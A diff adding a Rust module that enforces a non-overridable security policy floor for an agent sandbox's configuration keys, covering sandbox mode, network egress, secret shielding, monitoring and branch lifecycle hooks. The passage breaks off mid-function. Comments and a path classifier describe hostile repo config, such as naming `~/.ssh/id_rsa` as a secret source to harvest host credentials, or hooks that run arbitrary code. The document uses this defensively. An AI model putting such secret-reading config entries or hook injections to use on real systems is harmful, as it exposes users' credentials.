@@ -1,0 +1,2638 @@
+// Copyright 2026 Schelling Point Labs Inc
+// SPDX-License-Identifier: AGPL-3.0-only
+
+//! The **monotonic policy floor** for security-critical configuration keys, and
+//! the non-overridable **third-party-grant floor** applied last on top of it.
+//!
+//! TPWI **M17**. The normative text is `specs/Configuration.md` §"Security-critical
+//! keys and the monotonic policy floor" and
+//! `platform/specs/Third-Party-Web-Integration.md` §"Third-party-grant policy floor
+//! (non-overridable)".
+//!
+//! # Why this module exists
+//!
+//! Every subsystem resolved its security controls by **ordinary precedence**, so a
+//! hostile repository `.agents/config.toml`, a stray CLI flag or an environment
+//! variable could silently *relax* a control before a grant's invariants applied.
+//! This module is the one place that decides, per key:
+//!
+//! 1. **Is the key security-critical at all?** [`SecurityCriticalKey`] is a closed
+//!    enum declared by the `security_critical_keys!` macro, which emits the
+//!    variant list, [`SecurityCriticalKey::ALL`], and three exhaustive `match`es
+//!    from the *same* declaration. A key cannot be added without a dotted
+//!    spelling, a lattice classification and a grant-floor rule, and it cannot be
+//!    added without appearing in `ALL` — none of those is a separate list that can
+//!    drift.
+//! 2. **May the requesting scope set it?** A lower-trust scope may make policy
+//!    **stricter** but never **weaker** ([`apply_scope_floor`]).
+//! 3. **Does the grant forbid the result?** The enforced system/org/**grant**
+//!    policy is applied **last**, as a non-overridable constraint, and it
+//!    **refuses** rather than silently downgrading ([`GrantFloor`]).
+//!
+//! # Three tiers, and why the grant is not one of them
+//!
+//! The Extras floor (`ah_extensions::floor`) has two tiers: untrusted workspace
+//! scopes, and everything else. That is right for Extras and **wrong** here,
+//! because a third-party grant must not be relaxable by the invoking user's own
+//! flags either. So scopes carry a three-valued [`ConfigScopeTier`]:
+//!
+//! | tier | may narrow | may relax |
+//! |---|---|---|
+//! | [`ConfigScopeTier::Untrusted`] (repo, repo-user) | yes | no |
+//! | [`ConfigScopeTier::InvokingUser`] (env, `--config`, flags) | yes | only with no grant |
+//! | [`ConfigScopeTier::Configured`] (system, org, team, user, workspace) | yes | only with no grant |
+//!
+//! and the **grant is not a scope at all**. It enters as [`SessionPolicy`], applied
+//! after every scope has been resolved — which is the only shape in which "applied
+//! last as a non-overridable constraint" is true by construction rather than by a
+//! precedence number somebody has to keep correct.
+//!
+//! # Dependency direction
+//!
+//! `config-core` depends on **this** crate, so `config_core::Scope` cannot appear
+//! here. The mapping `Scope -> ConfigScopeTier` therefore lives in `config-core`
+//! as an exhaustive `match` (`Scope::trust_tier`), which is also where it belongs:
+//! adding a `Scope` variant is a compile error at the mapping rather than a
+//! silently-trusted new scope. `ah_extensions::floor` consumes the same mapping so
+//! there is exactly one definition of "is this scope trusted".
+
+use std::collections::HashSet;
+use std::fmt;
+
+use crate::session_trust::ThirdPartyGrantPresence;
+
+/// The trust tier a configuration scope carries for security-critical keys.
+///
+/// Exhaustive on purpose: a consumer must decide what it does for all three.
+#[derive(Clone, Copy, Debug, Eq, PartialEq, Ord, PartialOrd, Hash)]
+pub enum ConfigScopeTier {
+    /// Workspace scopes whose content is **attacker-supplied** when a repository
+    /// is cloned: the in-tree `.agents/config.toml` and `.agents/config.user.toml`.
+    /// May narrow a security-critical value; may never relax one.
+    Untrusted,
+    /// The invoking user's own per-invocation input: `AH_*` environment
+    /// variables, `--config`, and command-line flags. Trusted for the *user's own*
+    /// session; **not** trusted to relax a third-party grant's floor.
+    InvokingUser,
+    /// Administratively authored configuration: the system file, the database
+    /// org/team/workspace/repository layers, and the user's own config file.
+    Configured,
+}
+
+impl ConfigScopeTier {
+    /// Every tier, weakest first.
+    pub const ALL: &'static [Self] = &[Self::Untrusted, Self::InvokingUser, Self::Configured];
+
+    /// The stable tag used in diagnostics.
+    pub const fn id(self) -> &'static str {
+        match self {
+            Self::Untrusted => "untrusted",
+            Self::InvokingUser => "invoking-user",
+            Self::Configured => "configured",
+        }
+    }
+
+    /// Whether this tier is trusted for the **Extras** security-critical grant
+    /// dimension.
+    ///
+    /// `ah_extensions::floor` calls this so the Extras floor and the
+    /// security-critical floor cannot disagree about which scopes are untrusted.
+    /// The Extras floor deliberately trusts the invoking user's own input (a
+    /// `--with` flag is an explicit instruction), which is why this is a question
+    /// about the tier rather than a second scope table.
+    pub const fn is_trusted_for_extras_floor(self) -> bool {
+        match self {
+            Self::Untrusted => false,
+            Self::InvokingUser | Self::Configured => true,
+        }
+    }
+
+    /// Whether a scope in this tier may **relax** a security-critical value when
+    /// no third-party grant is in force.
+    pub const fn may_relax_without_grant(self) -> bool {
+        match self {
+            Self::Untrusted => false,
+            Self::InvokingUser | Self::Configured => true,
+        }
+    }
+}
+
+impl fmt::Display for ConfigScopeTier {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        f.write_str(self.id())
+    }
+}
+
+/// A configuration scope, reduced to the two facts the floor needs: a stable tag
+/// for diagnostics and its [`ConfigScopeTier`].
+///
+/// Deliberately not `config_core::Scope`: see the module docs on dependency
+/// direction. The `tag` is whatever the caller's scope renderer prints, so a
+/// diagnostic from the floor names the same scope the rest of the CLI does.
+#[derive(Clone, Debug, Eq, PartialEq)]
+pub struct ScopeRef {
+    /// Human-readable scope tag (`repo`, `user`, `command-line`, …).
+    pub tag: String,
+    /// The trust tier.
+    pub tier: ConfigScopeTier,
+}
+
+impl ScopeRef {
+    /// Construct a scope reference.
+    pub fn new(tag: impl Into<String>, tier: ConfigScopeTier) -> Self {
+        Self {
+            tag: tag.into(),
+            tier,
+        }
+    }
+}
+
+impl fmt::Display for ScopeRef {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        write!(f, "{}", self.tag)
+    }
+}
+
+/// A security-critical configuration value, in the three shapes the key set uses.
+///
+/// A closed value domain rather than `serde_json::Value`: every lattice decision
+/// below is an exhaustive `match` over these three, so a fourth shape cannot be
+/// introduced without the compiler asking what its ordering is.
+#[derive(Clone, Debug, Eq, PartialEq)]
+pub enum SecurityValue {
+    /// A boolean knob (`sandbox.debug`, `allow-network`, …).
+    Bool(bool),
+    /// A string-valued selector (`sandbox.mode`, `secret-shielding.mode`, …).
+    Text(String),
+    /// A list of strings — path lists and secret sources.
+    List(Vec<String>),
+}
+
+impl SecurityValue {
+    /// Convenience constructor for a text value.
+    pub fn text(value: impl Into<String>) -> Self {
+        Self::Text(value.into())
+    }
+
+    /// Convenience constructor for a list value.
+    pub fn list<I, S>(values: I) -> Self
+    where
+        I: IntoIterator<Item = S>,
+        S: Into<String>,
+    {
+        Self::List(values.into_iter().map(Into::into).collect())
+    }
+}
+
+impl fmt::Display for SecurityValue {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        match self {
+            Self::Bool(b) => write!(f, "{b}"),
+            Self::Text(s) => write!(f, "{s:?}"),
+            Self::List(items) => {
+                f.write_str("[")?;
+                for (index, item) in items.iter().enumerate() {
+                    if index > 0 {
+                        f.write_str(", ")?;
+                    }
+                    write!(f, "{item:?}")?;
+                }
+                f.write_str("]")
+            }
+        }
+    }
+}
+
+/// How a security-critical key orders its values, so "stricter" and "weaker" are
+/// decidable rather than a matter of opinion.
+#[derive(Clone, Copy, Debug, Eq, PartialEq)]
+pub enum Monotonicity {
+    /// A boolean whose **safe** value is the one carried here; the other spelling
+    /// is a relaxation.
+    BoolSafe(bool),
+    /// An ordered ladder of spellings, **weakest first**. A value not on the
+    /// ladder is treated as unordered (reported, never auto-clamped) rather than
+    /// as either extreme — guessing would be a silent relaxation half the time.
+    Ladder(&'static [&'static str]),
+    /// A list where **adding** an entry relaxes policy (host path grants, secret
+    /// sources): a lower-trust scope may only remove entries.
+    GrowIsRelaxing,
+    /// A list where **adding** an entry tightens policy (`blacklist-paths`): a
+    /// lower-trust scope may only extend it.
+    GrowIsTightening,
+    /// No lattice order over the value domain — reported by
+    /// `ah config --explain-security`, never automatically clamped. `Configuration.md`
+    /// says this explicitly for `agent-session-user`: there is no ordering over
+    /// account names, so the mechanism is disclosure plus a pin, not a clamp.
+    Unordered,
+}
+
+/// The stable identifier of a floor refusal, and the typed error the launch path
+/// reports.
+///
+/// The ids are part of the CLI contract: `third_party_monitoring_required` is
+/// named normatively in the TPWI milestone ledger, and the rest follow the same
+/// `third_party_*` / `untrusted_*` shape so an operator can grep a refusal.
+#[derive(Clone, Copy, Debug, Eq, PartialEq)]
+pub enum FloorRefusalKind {
+    /// A third-party grant must resolve to the named, versioned
+    /// `third_party_native_minimal_v1` profile; a generic profile is refused.
+    ThirdPartySandboxProfileRequired,
+    /// `sandbox.mode` may not be relaxed under a grant.
+    ThirdPartySandboxModeForbidden,
+    /// `sandbox.debug`/ptrace is forced off under a grant.
+    ThirdPartyDebugForbidden,
+    /// Network egress is brokered-only under a grant.
+    ThirdPartyNetworkBrokeredOnly,
+    /// The compound R3 invariant:
+    /// `monitoring_profile == "third_party_no_store" && secret_shielding != "off"`.
+    /// Both conjuncts report this one id, because it is one invariant — and it is
+    /// the id `--no-monitoring` under a grant must produce.
+    ThirdPartyMonitoringRequired,
+    /// The plaintext request/response writer is unreachable under a grant.
+    ThirdPartyPlaintextArtifactsForbidden,
+    /// A host filesystem carve-out may not be granted under a grant.
+    ThirdPartyHostPathGrantForbidden,
+    /// A repo-provided lifecycle hook may not run under a grant, with or without
+    /// consent.
+    ThirdPartyRepoHookForbidden,
+    /// A scope asked for a weaker session trust class than the floor allows.
+    ThirdPartyTrustClassRelaxation,
+    /// An untrusted scope declared a secret-shielding source outside the
+    /// workspace — the host-secret ingestion oracle.
+    UntrustedSecretSourceForbidden,
+}
+
+impl FloorRefusalKind {
+    /// Every refusal kind, in declaration order.
+    pub const ALL: &'static [Self] = &[
+        Self::ThirdPartySandboxProfileRequired,
+        Self::ThirdPartySandboxModeForbidden,
+        Self::ThirdPartyDebugForbidden,
+        Self::ThirdPartyNetworkBrokeredOnly,
+        Self::ThirdPartyMonitoringRequired,
+        Self::ThirdPartyPlaintextArtifactsForbidden,
+        Self::ThirdPartyHostPathGrantForbidden,
+        Self::ThirdPartyRepoHookForbidden,
+        Self::ThirdPartyTrustClassRelaxation,
+        Self::UntrustedSecretSourceForbidden,
+    ];
+
+    /// The stable, greppable identifier. Exhaustive `match`: a new kind without an
+    /// id fails to compile.
+    pub const fn id(self) -> &'static str {
+        match self {
+            Self::ThirdPartySandboxProfileRequired => "third_party_sandbox_profile_required",
+            Self::ThirdPartySandboxModeForbidden => "third_party_sandbox_mode_forbidden",
+            Self::ThirdPartyDebugForbidden => "third_party_debug_forbidden",
+            Self::ThirdPartyNetworkBrokeredOnly => "third_party_network_brokered_only",
+            Self::ThirdPartyMonitoringRequired => "third_party_monitoring_required",
+            Self::ThirdPartyPlaintextArtifactsForbidden => {
+                "third_party_plaintext_artifacts_forbidden"
+            }
+            Self::ThirdPartyHostPathGrantForbidden => "third_party_host_path_grant_forbidden",
+            Self::ThirdPartyRepoHookForbidden => "third_party_repo_hook_forbidden",
+            Self::ThirdPartyTrustClassRelaxation => "third_party_trust_class_relaxation",
+            Self::UntrustedSecretSourceForbidden => "untrusted_secret_source_forbidden",
+        }
+    }
+}
+
+impl fmt::Display for FloorRefusalKind {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        f.write_str(self.id())
+    }
+}
+
+/// The non-overridable constraint a third-party grant places on one key.
+///
+/// Every variant either **pins** an absent value or **refuses** a differing one.
+/// None of them downgrades a requested value silently, which is the ledger's
+/// requirement ("each item a hard launch gate that refuses rather than
+/// downgrades"): the pin only ever applies where nothing was requested.
+#[derive(Clone, Copy, Debug, Eq, PartialEq)]
+pub enum GrantFloor {
+    /// Pinned to exactly `required`. An absent request takes it; a request that is
+    /// not **byte-equal** to it is refused. Not trimmed and not case-folded: the
+    /// profile name is versioned, so `third_party_native_minimal_v2` and
+    /// `Third_Party_Native_Minimal_V1` are different profiles and neither is this
+    /// one.
+    Pin {
+        /// The one accepted spelling.
+        required: &'static str,
+        /// Reported when a different spelling was requested.
+        refusal: FloorRefusalKind,
+    },
+    /// Pinned to a boolean. An absent request takes `required`; the other
+    /// spelling is refused.
+    PinBool {
+        /// The one accepted value.
+        required: bool,
+        /// Reported when the other value was requested.
+        refusal: FloorRefusalKind,
+    },
+    /// `forbidden` is refused; an absent request takes `floor`; any other value
+    /// stands. This is the shape of `secret_shielding != "off"`, where both `on`
+    /// and `strict` satisfy the invariant so a single pin would be wrong.
+    Forbid {
+        /// The spelling that violates the invariant.
+        forbidden: &'static str,
+        /// The value an absent request resolves to.
+        floor: &'static str,
+        /// Reported when `forbidden` was requested.
+        refusal: FloorRefusalKind,
+    },
+    /// Every entry must be **workspace-relative** (see [`classify_path_source`]);
+    /// an entry that escapes the workspace is refused. An absent or empty list
+    /// stays as it is.
+    WorkspaceRelativeOnly {
+        /// Reported for the first escaping entry.
+        refusal: FloorRefusalKind,
+    },
+    /// Only a [`ConfigScopeTier::Configured`] scope may set it under a grant; a
+    /// request from an **untrusted** scope *or* from the **invoking user's own
+    /// input** is refused.
+    ///
+    /// # Why the invoking user's own flags are refused here too
+    ///
+    /// This is the one rule that makes the three-valued tier load-bearing rather
+    /// than decorative, and it exists because of a real hole: `[branch]`
+    /// lifecycle hooks run arbitrary code, and `rest_branch_cmd` treats a
+    /// `--branch-post-create` flag or an `AH_BRANCH_POST_CREATE` environment
+    /// variable as an explicit, trusted instruction from the running user — which
+    /// it is, for the user's own session. Under a third-party BYOS grant the
+    /// session is *not* the user's own: the executor composes the child
+    /// environment, and TPWI's floor says explicitly that it cannot be relaxed
+    /// "by CLI flags, `--config`, environment variables, or repo/repo-user
+    /// config". So an env-provided hook under a grant is arbitrary code
+    /// execution through the one door the floor left open.
+    ConfiguredScopesOnly {
+        /// Reported when an untrusted or invoking-user scope set it.
+        refusal: FloorRefusalKind,
+    },
+    /// The grant adds nothing beyond the monotonic lattice.
+    LatticeOnly,
+}
+
+/// The classification of a configuration key.
+///
+/// The deliverable's first clause is exactly this split, and it is a *total*
+/// function of the dotted spelling: [`classify_key`] answers it for any key,
+/// security-critical or not.
+#[derive(Clone, Copy, Debug, Eq, PartialEq)]
+pub enum KeyClass {
+    /// Resolved by ordinary precedence.
+    OrdinaryPreference,
+    /// Resolved by the monotonic lattice plus the enforced floor.
+    SecurityCritical(SecurityCriticalKey),
+}
+
+/// What the lattice falls back to for a security-critical key when **no trusted
+/// scope named a value** and a lower-trust scope asks to relax it.
+///
+/// # Why this is a per-key decision and not derived from the lattice
+///
+/// The first draft derived it: every `Ladder` key fell back to its strictest
+/// rung, every `BoolSafe` key to its safe value. That is wrong in both
+/// directions, and the ledger's own required positive control caught it.
+///
+/// - `secret-shielding.mode` defaults to **`off`** — shielding is opt-in — so
+///   clamping a lone repo scope's `off` up to `strict` would *enable* a feature
+///   nobody asked for.
+/// - `sandbox.debug` and `sandbox.containers` default to **`true`**
+///   (`SandboxConfig::effective_debug` is `unwrap_or(true)`), so a repo's `true`
+///   is not a relaxation of anything.
+/// - and `session.trust-class` must honour a repo-scope `trusted-local` request
+///   when there is no grant and no stricter trusted scope — that is the
+///   one-variable-changed positive control TPWI M17's verification names
+///   explicitly, and a strictest-rung fallback made it impossible.
+///
+/// `Configuration.md` says the honest rule: a lower-trust relaxation *"may only
+/// ever be honored if **no** higher-trust scope mandates something stricter"*. So
+/// the fallback exists only where the safe value **is** the key's default — the
+/// case the same document describes as a repo *"relaxing the user's secure
+/// defaults"*.
+#[derive(Clone, Copy, Debug, Eq, PartialEq)]
+pub enum AbsentFloor {
+    /// The key's own safe value is the floor even with no trusted scope present,
+    /// because that safe value is also the key's default. A lower-trust scope
+    /// asking for the other value is relaxing a default.
+    SafeValueIsTheDefault,
+    /// With no trusted scope value there is nothing to be stricter than, so a
+    /// lower-trust request stands. The grant floor still applies on top.
+    LowerScopeStands,
+}
+
+/// Declare the closed set of security-critical keys **together with** their
+/// dotted spellings, lattice classifications and grant-floor rules.
+///
+/// One declaration produces the enum, `ALL`, and three exhaustive `match`es, so
+/// none of the four can drift out of step with the others. Adding a variant
+/// without a dotted spelling, a lattice rule or a grant rule does not compile;
+/// adding one without putting it in `ALL` is not expressible. A duplicated dotted
+/// spelling produces an `unreachable_patterns` warning in `from_dotted`, which the
+/// clippy gate escalates to an error.
+macro_rules! security_critical_keys {
+    (
+        $(
+            $(#[$meta:meta])*
+            $variant:ident => $dotted:literal, $lattice:expr, $absent:expr, $grant:expr;
+        )+
+    ) => {
+        /// A configuration key resolved by the monotonic policy lattice rather
+        /// than by ordinary precedence.
+        ///
+        /// Declared by `security_critical_keys!`; see that macro for why the
+        /// variant list, [`Self::ALL`] and the three classifications cannot drift
+        /// apart.
+        #[derive(Clone, Copy, Debug, Eq, PartialEq, Hash)]
+        pub enum SecurityCriticalKey {
+            $( $(#[$meta])* $variant, )+
+        }
+
+        impl SecurityCriticalKey {
+            /// Every security-critical key, in declaration order. Emitted from the
+            /// same declaration as the variants, so it cannot omit one.
+            pub const ALL: &'static [Self] = &[ $( Self::$variant, )+ ];
+
+            /// The dotted configuration path.
+            pub const fn dotted(self) -> &'static str {
+                match self { $( Self::$variant => $dotted, )+ }
+            }
+
+            /// How this key's values are ordered from weaker to stricter.
+            pub const fn lattice(self) -> Monotonicity {
+                match self { $( Self::$variant => $lattice, )+ }
+            }
+
+            /// What the lattice falls back to when no trusted scope named a value.
+            pub const fn absent_floor(self) -> AbsentFloor {
+                match self { $( Self::$variant => $absent, )+ }
+            }
+
+            /// The non-overridable constraint a third-party grant places on it.
+            pub const fn grant_floor(self) -> GrantFloor {
+                match self { $( Self::$variant => $grant, )+ }
+            }
+
+            /// Resolve a dotted path to its key, if it is security-critical.
+            pub fn from_dotted(dotted: &str) -> Option<Self> {
+                match dotted {
+                    $( $dotted => Some(Self::$variant), )+
+                    _ => None,
+                }
+            }
+        }
+    };
+}
+
+/// The one accepted sandbox profile for a third-party grant: **named and
+/// versioned**. A generic `local`/`container`/`disabled` is not this profile, and
+/// neither is `…_v2`.
+pub const THIRD_PARTY_SANDBOX_PROFILE: &str = "third_party_native_minimal_v1";
+
+/// The one accepted monitoring profile for a third-party grant.
+pub const THIRD_PARTY_MONITORING_PROFILE: &str = "third_party_no_store";
+
+/// The `secret-shielding.mode` spelling the third-party floor forbids.
+pub const SHIELDING_OFF: &str = "off";
+
+security_critical_keys! {
+    /// `[sandbox] mode`.
+    ///
+    /// The ladder is the **representable** domain, which is exactly
+    /// [`crate::sandbox::SandboxMode`]'s two variants: `dynamic` gates the first
+    /// access to a non-allowed path interactively, `static` is read-only with a
+    /// blacklist and no gating, so `static` is the stricter rung.
+    ///
+    /// The deliverable's *"generic `local`/`container`/`disabled` rejected"* does
+    /// **not** live here, and putting it here would be a dead label. Those three
+    /// spellings are refused one layer further down — `SandboxMode` is a closed
+    /// serde enum, so a repo config writing `mode = "disabled"` fails schema
+    /// validation and never reaches the floor at all (unrepresentable beats
+    /// refused) — and, as *profile* names, they are refused by
+    /// [`SecurityCriticalKey::SandboxProfile`]'s exact-match pin below.
+    SandboxMode => "sandbox.mode",
+        Monotonicity::Ladder(&["dynamic", "static"]),
+        // absent floor: the default is `dynamic`, not the stricter `static`.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::Pin { required: "static", refusal: FloorRefusalKind::ThirdPartySandboxModeForbidden };
+    /// `[sandbox] profile` — the named, versioned confinement profile. TPWI's
+    /// floor rejects the generic modes in favour of this.
+    SandboxProfile => "sandbox.profile",
+        Monotonicity::Unordered,
+        // absent floor: no default profile, and no ordering over names.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::Pin { required: THIRD_PARTY_SANDBOX_PROFILE, refusal: FloorRefusalKind::ThirdPartySandboxProfileRequired };
+    /// `[sandbox] allow-network` — brokered-only under a grant.
+    SandboxAllowNetwork => "sandbox.allow-network",
+        Monotonicity::BoolSafe(false),
+        // absent floor: defaults to `false`.
+        AbsentFloor::SafeValueIsTheDefault,
+        GrantFloor::PinBool { required: false, refusal: FloorRefusalKind::ThirdPartyNetworkBrokeredOnly };
+    /// `[sandbox] debug` — ptrace inside the sandbox; forced off under a grant (N4).
+    SandboxDebug => "sandbox.debug",
+        Monotonicity::BoolSafe(false),
+        // absent floor: `effective_debug()` defaults to TRUE; the grant floor forces it off.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::PinBool { required: false, refusal: FloorRefusalKind::ThirdPartyDebugForbidden };
+    /// `[sandbox] containers`.
+    SandboxContainers => "sandbox.containers",
+        Monotonicity::BoolSafe(false),
+        // absent floor: `effective_containers()` defaults to TRUE.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::PinBool { required: false, refusal: FloorRefusalKind::ThirdPartySandboxModeForbidden };
+    /// `[sandbox] vm`.
+    SandboxVm => "sandbox.vm",
+        Monotonicity::BoolSafe(false),
+        // absent floor: `effective_vm()` defaults to TRUE.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::PinBool { required: false, refusal: FloorRefusalKind::ThirdPartySandboxModeForbidden };
+    /// `[sandbox] allow-kvm`.
+    SandboxAllowKvm => "sandbox.allow-kvm",
+        Monotonicity::BoolSafe(false),
+        // absent floor: `effective_allow_kvm()` defaults to false.
+        AbsentFloor::SafeValueIsTheDefault,
+        GrantFloor::PinBool { required: false, refusal: FloorRefusalKind::ThirdPartySandboxModeForbidden };
+    /// `[sandbox] rw-paths` — a host read/write carve-out.
+    SandboxRwPaths => "sandbox.rw-paths",
+        Monotonicity::GrowIsRelaxing,
+        // absent floor: defaults to the empty list; adding host rw is a relaxation.
+        AbsentFloor::SafeValueIsTheDefault,
+        GrantFloor::WorkspaceRelativeOnly { refusal: FloorRefusalKind::ThirdPartyHostPathGrantForbidden };
+    /// `[sandbox] overlay-paths`.
+    SandboxOverlayPaths => "sandbox.overlay-paths",
+        Monotonicity::GrowIsRelaxing,
+        // absent floor: defaults to the empty list.
+        AbsentFloor::SafeValueIsTheDefault,
+        GrantFloor::WorkspaceRelativeOnly { refusal: FloorRefusalKind::ThirdPartyHostPathGrantForbidden };
+    /// `[sandbox] blacklist-paths` — may only ever be **extended** by a lower scope.
+    SandboxBlacklistPaths => "sandbox.blacklist-paths",
+        Monotonicity::GrowIsTightening,
+        // absent floor: growing tightens; there is no strictest finite list.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::LatticeOnly;
+    /// `[secret-shielding] mode` — half of the R3 compound invariant.
+    SecretShieldingMode => "secret-shielding.mode",
+        Monotonicity::Ladder(&["off", "on", "strict"]),
+        // absent floor: defaults to `off` -- shielding is opt-in.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::Forbid { forbidden: SHIELDING_OFF, floor: "on", refusal: FloorRefusalKind::ThirdPartyMonitoringRequired };
+    /// `[secret-shielding] patterns` — the undeclared-secret backstop; `true` is
+    /// the safe value, so this is the one boolean whose safe spelling is not `false`.
+    SecretShieldingPatterns => "secret-shielding.patterns",
+        Monotonicity::BoolSafe(true),
+        // absent floor: the backstop is opt-in, so `true` is not the default.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::LatticeOnly;
+    /// `[[secret-shielding.secrets]]` sources — the host-secret ingestion oracle
+    /// if a repository may name arbitrary host paths.
+    ///
+    /// # Why this is `Unordered` and not `GrowIsRelaxing`
+    ///
+    /// The first draft classified it as `GrowIsRelaxing` by analogy with
+    /// `rw-paths`, and its own test caught the mistake: with no trusted scope
+    /// present the lattice clamped a repo's `from-files = [".env"]` to the empty
+    /// list, so a project could never declare a secret source at all — breaking the
+    /// documented feature (`Configuration.md`: *"Repo / repo-user scope **may**
+    /// reference only paths that are workspace-relative…"*, and *"the `secrets`
+    /// list is **accumulated** across layers"*).
+    ///
+    /// The analogy was wrong because the two lists carry opposite risk. Adding an
+    /// `rw-paths` entry **widens** what the agent can write, so growth is
+    /// relaxation. Adding a secret source **widens what the proxy shields**, which
+    /// is strictly safer; the danger is the *shape* of each entry — a
+    /// `~/.ssh/id_rsa` from repo scope turns the proxy into a host-secret
+    /// ingestion oracle — and that is governed per-entry by
+    /// [`classify_path_source`] rather than by a count. So there is no lattice
+    /// order here, and the control is the tier check.
+    SecretShieldingSources => "secret-shielding.secrets",
+        Monotonicity::Unordered,
+        // absent floor: accumulated across layers; governed per entry by shape.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::WorkspaceRelativeOnly { refusal: FloorRefusalKind::UntrustedSecretSourceForbidden };
+    /// The monitoring / request-capture profile — the other half of R3.
+    MonitoringProfile => "monitoring.profile",
+        Monotonicity::Ladder(&["disabled", "degraded", "default", THIRD_PARTY_MONITORING_PROFILE]),
+        // absent floor: no default profile; the grant floor pins it.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::Pin { required: THIRD_PARTY_MONITORING_PROFILE, refusal: FloorRefusalKind::ThirdPartyMonitoringRequired };
+    /// The plaintext request/response artifact writer (N8).
+    MonitoringPlaintextArtifacts => "monitoring.plaintext-artifacts",
+        Monotonicity::BoolSafe(false),
+        // absent floor: the plaintext writer is off by default.
+        AbsentFloor::SafeValueIsTheDefault,
+        GrantFloor::PinBool { required: false, refusal: FloorRefusalKind::ThirdPartyPlaintextArtifactsForbidden };
+    /// Raw LLM request/response body capture.
+    MonitoringRecordLlmBodies => "monitoring.record-llm-bodies",
+        Monotonicity::BoolSafe(false),
+        // absent floor: raw body capture is off by default.
+        AbsentFloor::SafeValueIsTheDefault,
+        GrantFloor::PinBool { required: false, refusal: FloorRefusalKind::ThirdPartyPlaintextArtifactsForbidden };
+    /// The session trust class — "third-party mode" in the deliverable's list.
+    SessionTrustClass => "session.trust-class",
+        Monotonicity::Ladder(&[
+            crate::session_trust::SessionTrustClass::TRUSTED_LOCAL_ID,
+            crate::session_trust::SessionTrustClass::THIRD_PARTY_NO_STORE_ID,
+        ]),
+        // absent floor: THE ledger positive control: with no grant and no stricter trusted scope, a repo-scope `trusted-local` request IS honoured.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::Pin {
+            required: crate::session_trust::SessionTrustClass::THIRD_PARTY_NO_STORE_ID,
+            refusal: FloorRefusalKind::ThirdPartyTrustClassRelaxation,
+        };
+    /// `[branch] pre-create` — arbitrary code from the workspace.
+    BranchPreCreate => "branch.pre-create",
+        Monotonicity::Unordered,
+        // absent floor: no ordering over command text.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::ConfiguredScopesOnly { refusal: FloorRefusalKind::ThirdPartyRepoHookForbidden };
+    /// `[branch] post-create`.
+    BranchPostCreate => "branch.post-create",
+        Monotonicity::Unordered,
+        // absent floor: no ordering over command text.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::ConfiguredScopesOnly { refusal: FloorRefusalKind::ThirdPartyRepoHookForbidden };
+    /// `[extras] default` / `[extensions] default` (EX3).
+    ExtrasDefault => "extras.default",
+        Monotonicity::GrowIsRelaxing,
+        // absent floor: `ah_extensions::floor` owns this key at Extra-name granularity.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::LatticeOnly;
+    /// `[extras.trust] unsigned` (EX7).
+    ExtrasTrustUnsigned => "extras.trust.unsigned",
+        Monotonicity::Ladder(&["allow", "warn", "deny"]),
+        // absent floor: the install-trust default is not the strictest rung.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::LatticeOnly;
+    /// `[extras.trust] require-signature` (EX7).
+    ExtrasTrustRequireSignature => "extras.trust.require-signature",
+        Monotonicity::BoolSafe(true),
+        // absent floor: signature enforcement is opt-in.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::LatticeOnly;
+    /// `[network] allow-dynamic-domains` (EG0).
+    NetworkAllowDynamicDomains => "network.allow-dynamic-domains",
+        Monotonicity::BoolSafe(false),
+        // absent floor: the egress broker is disarmed by default.
+        AbsentFloor::SafeValueIsTheDefault,
+        GrantFloor::PinBool { required: false, refusal: FloorRefusalKind::ThirdPartyNetworkBrokeredOnly };
+    /// `agent-session-user` (M13) — no ordering over account names, so disclosure
+    /// plus a pin rather than a clamp.
+    AgentSessionUser => "agent-session-user",
+        Monotonicity::Unordered,
+        // absent floor: no ordering over account names; disclosed and pinned, never clamped.
+        AbsentFloor::LowerScopeStands,
+        GrantFloor::ConfiguredScopesOnly { refusal: FloorRefusalKind::ThirdPartyRepoHookForbidden };
+}
+
+/// Classify any dotted configuration key.
+///
+/// Total over all strings: a key not in the security-critical set is an ordinary
+/// preference, which is the deliverable's two-class split stated as a function.
+pub fn classify_key(dotted: &str) -> KeyClass {
+    match SecurityCriticalKey::from_dotted(dotted) {
+        Some(key) => KeyClass::SecurityCritical(key),
+        None => KeyClass::OrdinaryPreference,
+    }
+}
+
+/// The shape of a declared path or glob, as far as the *configuration engine* can
+/// decide without touching the filesystem.
+///
+/// The filesystem half — canonicalization, non-symlink, inside-the-workspace **at
+/// open time** — is the proxy's job and is deliberately not modelled here: a
+/// config-time `realpath` is a TOCTOU window, not a check. What is decidable from
+/// the text alone is whether a source *could* stay inside the workspace at all,
+/// and that is the half a hostile repo config is refused by.
+#[derive(Clone, Copy, Debug, Eq, PartialEq)]
+pub enum PathSourceClass {
+    /// A relative path with no `..` component and no root-anchored or `**` glob.
+    WorkspaceRelative,
+    /// Home-anchored (`~`), which reaches the user's secrets by construction.
+    HomeAnchored,
+    /// Absolute (POSIX `/…`, a Windows drive, or a UNC path).
+    Absolute,
+    /// Contains a parent-directory component.
+    ParentTraversal,
+    /// A recursive (`**`) glob, which can match outside any intended subtree.
+    WideGlob,
+}
+
+impl PathSourceClass {
+    /// Every class, in the order [`classify_path_source`] tests them.
+    pub const ALL: &'static [Self] = &[
+        Self::WorkspaceRelative,
+        Self::HomeAnchored,
+        Self::Absolute,
+        Self::ParentTraversal,
+        Self::WideGlob,
+    ];
+
+    /// The stable tag used in diagnostics.
+    pub const fn id(self) -> &'static str {
+        match self {
